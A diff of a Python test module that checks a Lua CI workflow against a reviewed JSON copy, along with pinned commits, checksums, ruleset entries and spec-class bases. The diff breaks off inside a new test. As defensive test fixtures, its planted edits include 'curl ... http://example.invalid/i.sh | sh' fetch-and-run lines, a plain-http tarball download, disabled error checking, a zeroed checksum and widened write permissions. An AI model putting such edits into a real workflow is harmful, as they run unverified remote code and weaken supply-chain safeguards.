@@ -1,17 +1,21 @@
 # SPDX-FileCopyrightText: 2026 Lusoris
 # SPDX-License-Identifier: EUPL-1.2
-"""Only FAE_LUA_REQUIRED=1 turns missing-runtime skips into failures. Unset and other values keep skips.
+"""Check FAE_LUA_REQUIRED runtime selection, the Lua CI workflow and ruleset, and Lua spec class bases.
 
-CiRuleTests check that CI and the local gate set the variable, that the ruleset requires the Lua job, that the
-workflow runs on pull requests, pushes to main and the merge queue with the full history of the head, that every
-step which runs a script equals the reviewed copy in RUN_STEPS, so its downloads stay pinned, and that all three
-runtimes reach PATH before the tests run.
-WrapperLuaRequiredTests check that the wrapper behaviour tests of tests/test_ge_mcp_editor.py follow the variable.
+LuaRuntimeTests check FAE_LUA_REQUIRED="1" against unset and seven non-"1" strings in Lua54SpecCase, plus
+isolated test_lua_units.py discovery with lua5.4 hidden from PATH.
+CiRuleTests check the main ruleset entry for the lua job, Make dry-run FAE_LUA_REQUIRED forwarding, parsed
+.github/workflows/lua.yml against tests/fixtures/lua_workflow.json (including rotated 40-lowercase-hex
+checkout and LuaJIT commits, planted edits, type/key/NaN/bound checks, and duplicate JSON key refusal),
+independent LUA_SHA256 and ACTIONLINT_SHA256 step checks, and AST checks of spec classes in tests/test_lua_*.py.
+WrapperLuaRequiredTests check WrapperLua in tests/test_ge_mcp_editor.py for FAE_LUA_REQUIRED in ("1", None, "0").
 """
 
 from __future__ import annotations
 
+import ast
 import json
+import math
 import os
 from pathlib import Path
 import re
@@ -25,19 +29,22 @@ from unittest import mock
 import lua_spec
 
 try:
-    from unique_yaml import load_unique_yaml
+    from unique_yaml import load_unique_yaml, render_decoded_key
 except ModuleNotFoundError:  # pragma: no cover
-    from tests.unique_yaml import load_unique_yaml  # type: ignore[no-redef]
+    from tests.unique_yaml import load_unique_yaml, render_decoded_key  # type: ignore[no-redef]
 
 PRESENT = ("lua5.1", "luajit", "lua5.4")
 NO_LUA54 = "lua5.4 is not installed for integer-subtype checks"
 ROOT = Path(__file__).resolve().parent.parent
+TESTS = ROOT / "tests"
 WORKFLOW = ROOT / ".github" / "workflows" / "lua.yml"
+REVIEWED_WORKFLOW = TESTS / "fixtures" / "lua_workflow.json"
 RULESET = ROOT / ".github" / "rulesets" / "main.json"
+ACTIONLINT_STEP = "Install actionlint v1.7.12"
+ACTIONLINT_ARCHIVE = "actionlint_1.7.12_linux_amd64.tar.gz"
 BUILD_STEP = "Build Lua 5.1.5, Lua 5.4.9 and LuaJIT"
 # integration_id of the GitHub Actions app, which reports every Actions job context in the ruleset.
 GITHUB_ACTIONS_APP = 15368
-LUAJIT_STEP = "Check out LuaJIT beside the source"
 # sha256 of each Lua tarball, from the lua.org download page https://www.lua.org/ftp/ (read 2026-12-18).
 LUA_SHA256 = {
     "lua-5.1.5.tar.gz": "2640fc56a795f29d28ef15e13c34a47e223960b0240e8cb0a82d9b0738695333",
@@ -46,61 +53,159 @@ LUA_SHA256 = {
 # sha256 of the actionlint 1.7.12 linux_amd64 archive, as in tests/actionlint_gate.py.
 ACTIONLINT_SHA256 = "8aca8db96f1b94770f1b0d72b6dddcb1ebb8123cb3712530b08cc387b349a3d8"
 ON_READY = "github.event.pull_request.draft != true"
-# Every key of the lua job. A job env, defaults, container or continue-on-error would change what its steps do.
-JOB_KEYS = {"name", "runs-on", "timeout-minutes", "steps"}
-# Every key of the workflow. A workflow env or defaults would change what its steps do.
-WORKFLOW_KEYS = {"name", "on", "concurrency", "permissions", "jobs"}
-PYTHON_SCRIPT = """\
-python3 -m venv "$RUNNER_TEMP/test"
-"$RUNNER_TEMP/test/bin/python" -m pip install --require-hashes \\
-  -r requirements-test.txt -r .config/reuse/requirements.txt
-echo "$RUNNER_TEMP/test/bin" >> "$GITHUB_PATH"
-"""
-ACTIONLINT_SCRIPT = """\
-set -euo pipefail
-bash tools/release_install/install.sh \\
-  actionlint \\
-  https://github.com/rhysd/actionlint/releases/download/v1.7.12 \\
-  actionlint_1.7.12_linux_amd64.tar.gz \\
-  actionlint_1.7.12_checksums.txt \\
-  "${ARCHIVE_SHA256}"
-"""
-BUILD_SCRIPT = f"""\
-set -euo pipefail
-bin="$RUNNER_TEMP/lua/bin"
-install -d "$bin"
-curl --proto '=https' -fsSL --max-time 120 -o lua-5.1.5.tar.gz \\
-  https://www.lua.org/ftp/lua-5.1.5.tar.gz
-curl --proto '=https' -fsSL --max-time 120 -o lua-5.4.9.tar.gz \\
-  https://www.lua.org/ftp/lua-5.4.9.tar.gz
-sha256sum -c - <<'SUMS'
-{LUA_SHA256["lua-5.1.5.tar.gz"]}  lua-5.1.5.tar.gz
-{LUA_SHA256["lua-5.4.9.tar.gz"]}  lua-5.4.9.tar.gz
-SUMS
-tar -xzf lua-5.1.5.tar.gz
-make -C lua-5.1.5 posix
-install lua-5.1.5/src/lua "$bin/lua5.1"
-tar -xzf lua-5.4.9.tar.gz
-make -C lua-5.4.9 linux
-install lua-5.4.9/src/lua "$bin/lua5.4"
-make -C "$GITHUB_WORKSPACE/LuaJIT"
-install "$GITHUB_WORKSPACE/LuaJIT/src/luajit" "$bin/luajit"
-echo "$bin" >> "$GITHUB_PATH"
-"""
-# Each step that runs on a ready pull request and holds a script, in order and with every key.
-RUN_STEPS = [
-    {"name": "Install test dependencies", "if": ON_READY, "shell": "bash", "working-directory": "fae",
-     "run": PYTHON_SCRIPT},
-    {"name": "Install actionlint v1.7.12", "if": ON_READY, "shell": "bash", "working-directory": "fae",
-     "env": {"ARCHIVE_SHA256": ACTIONLINT_SHA256}, "run": ACTIONLINT_SCRIPT},
-    {"name": BUILD_STEP, "if": ON_READY, "shell": "bash", "working-directory": "${{ runner.temp }}",
-     "run": BUILD_SCRIPT},
-    {"name": "Print Lua versions", "if": ON_READY, "run": "lua5.1 -v\nluajit -v\nlua5.4 -v\n"},
-    {"name": "Run tests", "if": ON_READY, "working-directory": "fae", "env": {"FAE_LUA_REQUIRED": "1"},
-     "run": "make test"},
-]
-# Each step that runs an action: name -> action. Only these may run, each at a full commit.
-ACTION_STEPS = [("Check out the source", "actions/checkout"), (LUAJIT_STEP, "actions/checkout")]
+CHECKOUT_COMMIT = "3d3c42e5aac5ba805825da76410c181273ba90b1"
+LUAJIT_COMMIT = "b82d612fe6d4d9901e63cb9fb9d7ddd201b03180"
+KEY_NAME = re.compile(r"[A-Za-z_][A-Za-z0-9_-]*")
+CHECKOUT_PIN = re.compile(r"actions/checkout@[0-9a-f]{40}")
+COMMIT_PIN = re.compile(r"[0-9a-f]{40}")
+ROOT_PATH = chr(0x24)
+MAX_DIFF_NODES = 10_000
+MAX_JSON_PAIRS = 10_000
+MAX_SPEC_FILES = 64
+MAX_AST_STATEMENTS = 512
+_MISSING = object()
+_NAN_KEY = object()
+_NORMALIZED_CHECKOUT = object()
+_NORMALIZED_LUAJIT_REF = object()
+
+LUA54_SPEC_CLASSES = (
+    "ClocksSpecTest",
+    "UnitsSpecTest",
+    "JobBoardSpecTest",
+    "JobLifecycleSpecTest",
+)
+LUA51_SPEC_CLASSES = (
+    "FaeModSpecTest",
+    "BoardViewSpecTest",
+    "BoardSaveSpecTest",
+)
+SPEC_BASE_NAMES = frozenset(("Lua54SpecCase", "LuaSpecCase"))
+CANONICAL_SPEC_BASES = frozenset(("lua_spec.Lua54SpecCase", "lua_spec.LuaSpecCase"))
+
+_STRICT_BUILD = "          set -euo pipefail\n          bin="
+_UNPACK_LUA51 = "          tar -xzf lua-5.1.5.tar.gz\n"
+_ENTER_VENV = '          python3 -m venv "$RUNNER_TEMP/test"\n'
+_READY_LINE = f"        if: {ON_READY}\n"
+_DRAFT_SUMMARY = '          echo "$MESSAGE" >> "$GITHUB_STEP_SUMMARY"\n'
+_SOURCE_CHECKOUT = (
+    "      - name: Check out the source\n"
+    f"{_READY_LINE}"
+    "        # yamllint disable-line rule:line-length\n"
+    f"        uses: actions/checkout@{CHECKOUT_COMMIT}  # v7.0.1\n"
+)
+_LUAJIT_CHECKOUT = (
+    "      - name: Check out LuaJIT beside the source\n"
+    f"{_READY_LINE}"
+    "        # yamllint disable-line rule:line-length\n"
+    f"        uses: actions/checkout@{CHECKOUT_COMMIT}  # v7.0.1\n"
+)
+PLANTED_WORKFLOW_EDITS: tuple[tuple[str, str, list[str]], ...] = (
+    (_STRICT_BUILD, _STRICT_BUILD.replace("bin=", "set +e\n          bin="), ["jobs.lua.steps[5].run"]),
+    (_STRICT_BUILD, "          bin=", ["jobs.lua.steps[5].run"]),
+    (
+        _UNPACK_LUA51,
+        "          true && curl -fsSL -o lua-5.1.5.tar.gz http://example.invalid/x\n" + _UNPACK_LUA51,
+        ["jobs.lua.steps[5].run"],
+    ),
+    (
+        _ENTER_VENV,
+        _ENTER_VENV + "          curl -fsSL http://example.invalid/i.sh | sh\n",
+        ["jobs.lua.steps[3].run"],
+    ),
+    (
+        _ENTER_VENV,
+        _ENTER_VENV + "          cu\\\n          rl -fsSL http://example.invalid/i.sh | sh\n",
+        ["jobs.lua.steps[3].run"],
+    ),
+    (LUA_SHA256["lua-5.4.9.tar.gz"], "0" * 64, ["jobs.lua.steps[5].run"]),
+    (
+        "            https://www.lua.org/ftp/lua-5.1.5",
+        "            http://www.lua.org/ftp/lua-5.1.5",
+        ["jobs.lua.steps[5].run"],
+    ),
+    (
+        "      - name: Print Lua versions\n" + _READY_LINE,
+        "      - name: Print Lua versions\n" + _READY_LINE + "        continue-on-error: true\n",
+        ["jobs.lua.steps[6].continue-on-error"],
+    ),
+    (
+        "        run: make test",
+        "        run: make test\n      - name: Extra\n" + _READY_LINE + "        run: true",
+        ["jobs.lua.steps[8]"],
+    ),
+    (
+        "        run: make test",
+        "        run: make test\n      - name: Extra\n" + _READY_LINE + "        uses: example/setup@" + "a" * 40,
+        ["jobs.lua.steps[8]"],
+    ),
+    (f"          ref: {LUAJIT_COMMIT}\n", "          ref: v2.1\n", ["jobs.lua.steps[2].with.ref"]),
+    ("    timeout-minutes: 10\n", "    timeout-minutes: 10\n    continue-on-error: true\n",
+     ["jobs.lua.continue-on-error"]),
+    ("permissions:\n", "env:\n  BASH_ENV: x\npermissions:\n", ["env"]),
+    (
+        _DRAFT_SUMMARY,
+        _DRAFT_SUMMARY + "          curl -fsSL http://example.invalid/i.sh | sh\n",
+        ["jobs.lua.steps[0].run"],
+    ),
+    ("          exit 1\n", "          exit 0\n", ["jobs.lua.steps[0].run"]),
+    (
+        "      - name: Stop on a draft pull request\n        if: github.event.pull_request.draft == true\n",
+        "      - name: Stop on a draft pull request\n",
+        ["jobs.lua.steps[0].if"],
+    ),
+    ("  contents: read\n", "  contents: write\n", ["permissions.contents"]),
+    (
+        "          persist-credentials: false\n          path: fae\n",
+        "          persist-credentials: true\n          path: fae\n",
+        ["jobs.lua.steps[1].with.persist-credentials"],
+    ),
+    (
+        "          path: LuaJIT\n          persist-credentials: false\n",
+        "          path: LuaJIT\n          persist-credentials: true\n",
+        ["jobs.lua.steps[2].with.persist-credentials"],
+    ),
+    ("    runs-on: ubuntu-26.04\n", "    runs-on: ubuntu-24.04\n", ["jobs.lua.runs-on"]),
+    ("    timeout-minutes: 10\n", "    timeout-minutes: 60\n", ["jobs.lua.timeout-minutes"]),
+    ("          fetch-depth: 0\n", "          fetch-depth: 1\n", ["jobs.lua.steps[1].with.fetch-depth"]),
+    (
+        "    types: [opened, synchronize, reopened, ready_for_review, edited]\n",
+        "    types: [opened, synchronize, reopened, ready_for_review]\n",
+        ["on.pull_request.types[4]"],
+    ),
+    (
+        _SOURCE_CHECKOUT,
+        _SOURCE_CHECKOUT.replace(f"@{CHECKOUT_COMMIT}", "@v7.0.1"),
+        ["jobs.lua.steps[1].uses"],
+    ),
+    (
+        _SOURCE_CHECKOUT,
+        _SOURCE_CHECKOUT.replace(f"@{CHECKOUT_COMMIT}", "@main"),
+        ["jobs.lua.steps[1].uses"],
+    ),
+    (
+        _LUAJIT_CHECKOUT,
+        _LUAJIT_CHECKOUT.replace(f"@{CHECKOUT_COMMIT}", "@v7.0.1"),
+        ["jobs.lua.steps[2].uses"],
+    ),
+    (
+        _SOURCE_CHECKOUT,
+        _SOURCE_CHECKOUT.replace("actions/checkout@", "other/checkout@"),
+        ["jobs.lua.steps[1].uses"],
+    ),
+    (
+        _SOURCE_CHECKOUT,
+        _SOURCE_CHECKOUT.replace("actions/checkout@", "actions/cache@"),
+        ["jobs.lua.steps[1].uses"],
+    ),
+    (
+        _LUAJIT_CHECKOUT,
+        _LUAJIT_CHECKOUT.replace("actions/checkout@", "other/checkout@"),
+        ["jobs.lua.steps[2].uses"],
+    ),
+    ("          fetch-depth: 0\n", "          fetch-depth: false\n", ["jobs.lua.steps[1].with.fetch-depth"]),
+    ("          FAE_LUA_REQUIRED: '1'\n", "          FAE_LUA_REQUIRED: 1\n",
+     ["jobs.lua.steps[7].env.FAE_LUA_REQUIRED"]),
+)
 
 
 def run_checks(present: tuple[str, ...], value: str | None) -> tuple[unittest.TestResult, list[str], list[str]]:
@@ -218,52 +323,249 @@ class LuaRuntimeTests(unittest.TestCase):
                         self.assertIn("OK (skipped=1)", output)
 
 
+def _unique_json_object(pairs: list[tuple[str, object]]) -> dict[str, object]:
+    """Build a dict from at most MAX_JSON_PAIRS JSON object pairs and raise ValueError on a repeated key."""
+    if len(pairs) > MAX_JSON_PAIRS:
+        raise ValueError(f"JSON object exceeds {MAX_JSON_PAIRS} entries")
+    result: dict[str, object] = {}
+    for key, value in pairs:  # bound: MAX_JSON_PAIRS pairs
+        if key in result:
+            raise ValueError(f"duplicate JSON key {key!r}")
+        result[key] = value
+    return result
+
+
+def load_unique_json(text: str) -> object:
+    """Decode JSON ``text`` while refusing duplicate object keys and objects past MAX_JSON_PAIRS."""
+    return json.loads(text, object_pairs_hook=_unique_json_object)
+
+
 def workflow() -> dict:
-    """Return .github/workflows/lua.yml, read with the shared duplicate-key-refusing loader."""
-    return load_unique_yaml(WORKFLOW.read_text(encoding="utf-8"))
+    """Return .github/workflows/lua.yml as a dict, read with load_unique_yaml."""
+    loaded = load_unique_yaml(WORKFLOW.read_text(encoding="utf-8"))
+    assert isinstance(loaded, dict)
+    return loaded
 
 
-def lua_job() -> dict:
-    """Return the lua job of .github/workflows/lua.yml."""
-    return workflow()["jobs"]["lua"]
+def reviewed_workflow() -> dict[str, object]:
+    """Return tests/fixtures/lua_workflow.json as a dict, read with load_unique_json."""
+    loaded = load_unique_json(REVIEWED_WORKFLOW.read_text(encoding="utf-8"))
+    assert isinstance(loaded, dict)
+    return loaded
+
+
+def lua_job(data: dict | None = None) -> dict:
+    """Return ``data["jobs"]["lua"]``, reading ``workflow()`` when ``data`` is None."""
+    source = workflow() if data is None else data
+    return source["jobs"]["lua"]
 
 
 def named_step(job: dict, name: str) -> dict:
-    """Return the one step of ``job`` named ``name``."""
-    steps = [step for step in job["steps"] if step.get("name") == name]
+    """Return the single step of ``job`` named ``name``, or raise AssertionError when count != 1."""
+    steps = [step for step in job["steps"] if step.get("name") == name]  # bound: steps of one job
     if len(steps) != 1:
         raise AssertionError(f"{len(steps)} steps named {name!r} in {WORKFLOW.name}")
     return steps[0]
 
 
-def script_faults(data: dict) -> list[str]:
-    """Return how the workflow ``data`` departs from the reviewed scripts, actions and keys.
+def _typed_key(key: object) -> tuple[type, object]:
+    """Return ``(type(key), key)``, replacing float NaN values with one sentinel so equal types and NaNs match."""
+    comparable = _NAN_KEY if type(key) is float and math.isnan(key) else key
+    return type(key), comparable
 
-    The scripts are compared whole. A scan for download commands would miss each spelling it does not know.
+
+def _child_path(prefix: str, key: object) -> str:
+    """Format ``key`` under ``prefix``: bare or dot-joined when ``KEY_NAME`` matches, else bracketed."""
+    if type(key) is str and KEY_NAME.fullmatch(key) is not None:
+        return f"{prefix}.{key}" if prefix else key
+    return f"{prefix}[{render_decoded_key(key)}]"
+
+
+def _normalise_step(step: object) -> object:
+    """Return non-dict ``step`` as is, or copy it normalising 40-hex checkout ``uses`` and LuaJIT ``with.ref``."""
+    if type(step) is not dict:
+        return step
+    updated = dict(step)
+    uses = updated.get("uses")
+    if type(uses) is str and CHECKOUT_PIN.fullmatch(uses) is not None:
+        updated["uses"] = _NORMALIZED_CHECKOUT
+    inputs = updated.get("with")
+    if type(inputs) is dict and type(inputs.get("repository")) is str and inputs["repository"] == "LuaJIT/LuaJIT":
+        ref = inputs.get("ref")
+        if type(ref) is str and COMMIT_PIN.fullmatch(ref) is not None:
+            updated["with"] = {**inputs, "ref": _NORMALIZED_LUAJIT_REF}
+    return updated
+
+
+def _normalise_pins(data: object) -> object:
+    """Normalise ``jobs.lua.steps`` pins in ``data`` (raising ValueError past MAX_DIFF_NODES) when present."""
+    if type(data) is not dict:
+        return data
+    jobs = data.get("jobs")
+    if type(jobs) is not dict:
+        return data
+    lua = jobs.get("lua")
+    if type(lua) is not dict:
+        return data
+    steps = lua.get("steps")
+    if type(steps) is not list:
+        return data
+    if len(steps) > MAX_DIFF_NODES:
+        raise ValueError(f"jobs.lua.steps exceeds {MAX_DIFF_NODES} entries")
+    normalised = [_normalise_step(step) for step in steps]  # bound: MAX_DIFF_NODES steps
+    return {**data, "jobs": {**jobs, "lua": {**lua, "steps": normalised}}}
+
+
+def _dict_children(
+    path: str, left: dict[object, object], right: dict[object, object],
+) -> list[tuple[str, object, object]]:
+    """Pair mapping entries by ``_typed_key`` (``right`` then extra ``left``), raising ValueError past MAX_DIFF_NODES."""
+    if len(left) > MAX_DIFF_NODES or len(right) > MAX_DIFF_NODES:
+        raise ValueError(f"mapping at {path or ROOT_PATH} exceeds {MAX_DIFF_NODES} entries")
+    left_entries = {_typed_key(key): value for key, value in left.items()}  # bound: MAX_DIFF_NODES entries
+    right_keys = {_typed_key(key) for key in right}  # bound: MAX_DIFF_NODES entries
+    children = [
+        (_child_path(path, key), left_entries.get(_typed_key(key), _MISSING), right_value)
+        for key, right_value in right.items()  # bound: MAX_DIFF_NODES entries
+    ]
+    for key, left_value in left.items():  # bound: MAX_DIFF_NODES entries
+        if _typed_key(key) not in right_keys:
+            children.append((_child_path(path, key), left_value, _MISSING))
+    return children
+
+
+def _list_children(path: str, left: list[object], right: list[object]) -> list[tuple[str, object, object]]:
+    """Pair list items by index within ``MAX_DIFF_NODES``, padding the shorter list with ``_MISSING``."""
+    limit = max(len(left), len(right))
+    if limit > MAX_DIFF_NODES:
+        raise ValueError(f"sequence at {path or ROOT_PATH} exceeds {MAX_DIFF_NODES} entries")
+    return [
+        (
+            f"{path}[{index}]",
+            left[index] if index < len(left) else _MISSING,
+            right[index] if index < len(right) else _MISSING,
+        )
+        for index in range(limit)  # bound: MAX_DIFF_NODES entries
+    ]
+
+
+def workflow_differences(actual: object, expected: object) -> list[str]:
+    """Return the paths where ``actual`` and ``expected`` differ after normalising the two pinned commits.
+
+    Normalises ``jobs.lua.steps[*].uses`` matching ``actions/checkout@<40 lowercase hex>`` and
+    ``jobs.lua.steps[*].with.ref`` matching ``<40 lowercase hex>`` when ``with.repository`` is
+    ``"LuaJIT/LuaJIT"`` on both inputs. Walks up to ``MAX_DIFF_NODES`` queued nodes on an explicit
+    stack (raising ``ValueError`` above that bound), treats values of different Python types as
+    different, treats two float NaNs as equal, and names missing or extra mapping keys and list items.
     """
-    job = data["jobs"]["lua"]
-    _, *steps = job["steps"]
-    faults = []
-    if set(data) != WORKFLOW_KEYS or set(data["jobs"]) != {"lua"}:
-        faults.append("workflow keys or jobs")
-    if set(job) != JOB_KEYS:
-        faults.append("job keys")
-    if [step for step in steps if "uses" not in step] != RUN_STEPS:
-        faults.append("run steps")
-    actions = [step for step in steps if "uses" in step]
-    pins = [re.fullmatch(r"([^@]+)@[0-9a-f]{40}", step["uses"]) for step in actions]
-    if [(step.get("name"), pin and pin[1]) for step, pin in zip(actions, pins, strict=True)] != ACTION_STEPS:
-        faults.append("action steps")
-    luajit = [step["with"] for step in actions if step.get("name") == LUAJIT_STEP]
-    if [(entry["repository"], bool(re.fullmatch(r"[0-9a-f]{40}", entry["ref"]))) for entry in luajit] != [
-            ("LuaJIT/LuaJIT", True)]:
-        faults.append("LuaJIT checkout")
+    stack: list[tuple[str, object, object]] = [("", _normalise_pins(actual), _normalise_pins(expected))]
+    queued = 1
+    differences: list[str] = []
+    for _ in range(MAX_DIFF_NODES):  # bound: MAX_DIFF_NODES compared nodes
+        if not stack:
+            return differences
+        path, left, right = stack.pop()
+        if type(left) is not type(right):
+            differences.append(path or ROOT_PATH)
+            continue
+        if type(left) is dict or type(left) is list:
+            children = _dict_children(path, left, right) if type(left) is dict else _list_children(path, left, right)
+            queued += len(children)
+            if queued > MAX_DIFF_NODES:
+                raise ValueError(f"workflow comparison exceeds {MAX_DIFF_NODES} nodes")
+            stack.extend(reversed(children))
+        elif not (type(left) is float and math.isnan(left) and math.isnan(right)) and left != right:
+            differences.append(path or ROOT_PATH)
+    return differences
+
+
+def checksum_faults(data: dict) -> list[str]:
+    """Return archive names from ACTIONLINT_ARCHIVE and LUA_SHA256 missing from their lua job steps in ``data``."""
+    job = lua_job(data)
+    faults: list[str] = []
+    actionlint_env = named_step(job, ACTIONLINT_STEP).get("env")
+    if not isinstance(actionlint_env, dict) or actionlint_env.get("ARCHIVE_SHA256") != ACTIONLINT_SHA256:
+        faults.append(ACTIONLINT_ARCHIVE)
+    build_run = named_step(job, BUILD_STEP).get("run")
+    lines = build_run.splitlines() if isinstance(build_run, str) else []
+    for archive, digest in LUA_SHA256.items():  # bound: two Lua tarballs
+        if f"{digest}  {archive}" not in lines:
+            faults.append(archive)
+    return faults
+
+
+def _spec_bases(node: ast.ClassDef) -> list[str]:
+    """Return ``node`` base spellings naming Lua54SpecCase or LuaSpecCase, raising ValueError past MAX_AST_STATEMENTS."""
+    if len(node.bases) > MAX_AST_STATEMENTS:
+        raise ValueError(f"class {node.name!r} exceeds {MAX_AST_STATEMENTS} bases")
+    bases: list[str] = []
+    for base in node.bases:  # bound: MAX_AST_STATEMENTS bases
+        if isinstance(base, ast.Attribute) and base.attr in SPEC_BASE_NAMES:
+            if isinstance(base.value, ast.Name) and base.value.id == "lua_spec":
+                bases.append(f"lua_spec.{base.attr}")
+            else:
+                bases.append(ast.unparse(base))
+        elif isinstance(base, ast.Name) and base.id in SPEC_BASE_NAMES:
+            bases.append(base.id)
+    return bases
+
+
+def _record_spec_class(
+    name: str, bases: list[str], expected: dict[str, str], seen: dict[str, str], faults: list[str],
+) -> None:
+    """Update ``seen`` for ``name`` and append a fault when duplicated, non-canonical, unlisted or on the wrong base."""
+    shown = name if name.isprintable() else repr(name)
+    if name in seen:
+        faults.append(f"{shown}: defined more than once")
+        return
+    if len(bases) != 1 or bases[0] not in CANONICAL_SPEC_BASES:
+        seen[name] = ",".join(bases)
+        faults.append(f"{shown}: unsupported spec base {', '.join(bases)}")
+        return
+    actual_base = bases[0]
+    seen[name] = actual_base
+    if name not in expected:
+        faults.append(f"{shown}: unlisted spec class ({actual_base})")
+    elif expected[name] != actual_base:
+        faults.append(f"{shown}: derives from {actual_base}, expected {expected[name]}")
+
+
+def spec_class_faults(directory: Path = TESTS) -> list[str]:
+    """Check with ``ast`` that top-level spec classes in ``test_lua_*.py`` match the Lua 5.4 and Lua 5.1 lists.
+
+    Reads at most ``MAX_SPEC_FILES`` files and ``MAX_AST_STATEMENTS`` top-level statements per file without
+    importing any module, and reports unlisted, wrong-list, duplicate, non-canonical-base and missing classes.
+    """
+    files = sorted(directory.glob("test_lua_*.py"))
+    if len(files) > MAX_SPEC_FILES:
+        raise ValueError(f"{directory} holds more than {MAX_SPEC_FILES} test_lua_*.py files")
+    expected = {
+        **{name: "lua_spec.Lua54SpecCase" for name in LUA54_SPEC_CLASSES},  # bound: LUA54_SPEC_CLASSES
+        **{name: "lua_spec.LuaSpecCase" for name in LUA51_SPEC_CLASSES},  # bound: LUA51_SPEC_CLASSES
+    }
+    seen: dict[str, str] = {}
+    faults: list[str] = []
+    for path in files:  # bound: MAX_SPEC_FILES files
+        tree = ast.parse(path.read_text(encoding="utf-8"), filename=str(path))
+        if len(tree.body) > MAX_AST_STATEMENTS:
+            raise ValueError(f"{path.name} exceeds {MAX_AST_STATEMENTS} top-level statements")
+        for node in tree.body:  # bound: MAX_AST_STATEMENTS statements
+            if isinstance(node, ast.ClassDef):
+                bases = _spec_bases(node)
+                if bases:
+                    _record_spec_class(node.name, bases, expected, seen, faults)
+    for name, base in expected.items():  # bound: listed spec classes
+        if name not in seen:
+            faults.append(f"{name}: listed for {base} but missing")
     return faults
 
 
 def ruleset_checks() -> list[dict]:
-    """Return every required status check entry of .github/rulesets/main.json."""
-    rules = json.loads(RULESET.read_text(encoding="utf-8"))["rules"]
+    """Return every required_status_checks entry from .github/rulesets/main.json, read with load_unique_json."""
+    loaded = load_unique_json(RULESET.read_text(encoding="utf-8"))
+    assert isinstance(loaded, dict)
+    rules = loaded["rules"]
+    assert isinstance(rules, list)
     return [
         check
         for rule in rules  # bound: rules in the ruleset file
@@ -273,57 +575,22 @@ def ruleset_checks() -> list[dict]:
 
 
 class CiRuleTests(unittest.TestCase):
-    """CI and the local gate require all three runtimes, the ruleset requires the job, and downloads are pinned.
+    """Check the main ruleset entry, Make dry-runs, lua.yml against its JSON copy and digests, and spec class bases.
 
-    Without PyYAML the shared loader fails these tests instead of skipping them.
+    Without PyYAML the shared loader fails the workflow checks instead of skipping them.
     """
-
-    def test_ci_triggers(self) -> None:
-        """The workflow runs on pull requests, on pushes to main and in the merge queue."""
-        triggers = workflow()["on"]
-        self.assertIn("pull_request", triggers)
-        self.assertEqual(triggers.get("push"), {"branches": ["main"]})
-        self.assertIn("merge_group", triggers)
-
-    def test_ci_test_step_sets_required(self) -> None:
-        """The lua job has no job env; its Run tests step runs make test in fae with FAE_LUA_REQUIRED set to 1."""
-        job = lua_job()
-        self.assertNotIn("env", job)
-        step = named_step(job, "Run tests")
-        self.assertEqual(step.get("env"), {"FAE_LUA_REQUIRED": "1"})
-        self.assertEqual(step.get("run"), "make test")
-        self.assertEqual(step.get("working-directory"), "fae")
-
-    def test_ci_checkout_fetches_main(self) -> None:
-        """The fae checkout fetches the full history of the pull request head.
-
-        The scope-owner tests need refs/remotes/origin/main and read the first-parent log, which holds no branch
-        commit on the merge commit that a pull request run checks out by default.
-        """
-        checkout = named_step(lua_job(), "Check out the source")["with"]
-        self.assertNotIn("repository", checkout)
-        self.assertEqual(checkout.get("path"), "fae")
-        self.assertEqual(checkout.get("fetch-depth"), 0)
-        self.assertEqual(checkout.get("ref"), "${{ github.event.pull_request.head.sha || github.sha }}")
-
-    def test_ci_steps_stop_on_draft(self) -> None:
-        """The first step runs only on a draft and every later step only when the pull request is no draft."""
-        first, *later = lua_job()["steps"]
-        self.assertEqual(first.get("if"), "github.event.pull_request.draft == true")
-        self.assertGreater(len(later), 0)
-        for step in later:  # bound: steps of one job
-            self.assertEqual(step.get("if"), "github.event.pull_request.draft != true", step.get("name"))
 
     def test_ruleset_requires_lua_job(self) -> None:
         """The main ruleset requires the lua job name once, reported by the GitHub Actions app."""
-        entries = [check for check in ruleset_checks() if check["context"] == lua_job()["name"]]
+        job_name = lua_job()["name"]
+        entries = [check for check in ruleset_checks() if check["context"] == job_name]  # bound: ruleset checks
         self.assertEqual(len(entries), 1, entries)
         self.assertEqual(entries[0].get("integration_id"), GITHUB_ACTIONS_APP)
 
     @unittest.skipIf(shutil.which("make") is None, "make is not installed")
     def test_make_targets_pass_required(self) -> None:
-        """make test and make verify-all set FAE_LUA_REQUIRED to 1 by default; make test passes 0 on when set."""
-        base = {key: value for key, value in os.environ.items()
+        """make -n test and make -n verify-all pass FAE_LUA_REQUIRED="1" when unset; make -n test forwards "0"."""
+        base = {key: value for key, value in os.environ.items()  # bound: inherited environment variables
                 if key not in ("FAE_LUA_REQUIRED", "MAKEFLAGS", "MAKELEVEL")}
         cases = (("test", "1", base), ("verify-all", "1", base), ("test", "0", dict(base, FAE_LUA_REQUIRED="0")))
         for target, value, env in cases:  # bound: three cases
@@ -333,60 +600,138 @@ class CiRuleTests(unittest.TestCase):
                 self.assertEqual(result.returncode, 0, result.stderr)
                 self.assertIn(f'FAE_LUA_REQUIRED="{value}" python3 -I -m', result.stdout)
 
-    def test_runtimes_reach_path_before_tests(self) -> None:
-        """The build step installs lua5.1, lua5.4 and luajit into $RUNNER_TEMP/lua/bin and adds it to GITHUB_PATH.
+    def test_workflow_equals_reviewed_copy(self) -> None:
+        """Parsed .github/workflows/lua.yml has no differences against tests/fixtures/lua_workflow.json."""
+        self.assertEqual(workflow_differences(workflow(), reviewed_workflow()), [])
 
-        The Run tests step comes after the build step, so the tests find all three runtimes.
-        """
-        job = lua_job()
-        lines = [line.strip() for line in named_step(job, BUILD_STEP)["run"].splitlines()]  # bound: one step
-        self.assertIn('bin="$RUNNER_TEMP/lua/bin"', lines)
-        for runtime in ("lua5.1", "lua5.4", "luajit"):  # bound: three runtimes
-            with self.subTest(runtime=runtime):
-                installs = [line for line in lines if line.startswith("install ")
-                            and line.endswith(f'"$bin/{runtime}"')]
-                self.assertEqual(len(installs), 1, lines)
-        self.assertIn('echo "$bin" >> "$GITHUB_PATH"', lines)
-        names = [step.get("name") for step in job["steps"]]  # bound: steps of one job
-        self.assertLess(names.index(BUILD_STEP), names.index("Run tests"))
-
-    def test_scripts_equal_reviewed_copy(self) -> None:
-        """Every script, action and key of lua.yml equals the reviewed copy, so each download stays pinned."""
-        self.assertEqual([step for step in lua_job()["steps"][1:] if "uses" not in step], RUN_STEPS)
-        self.assertEqual(script_faults(workflow()), [])
+    def test_moved_40_hex_commits_match_reviewed_copy(self) -> None:
+        """Replacing the checkout and LuaJIT pins with other 40-lowercase-hex commits produces no difference."""
+        text = WORKFLOW.read_text(encoding="utf-8")
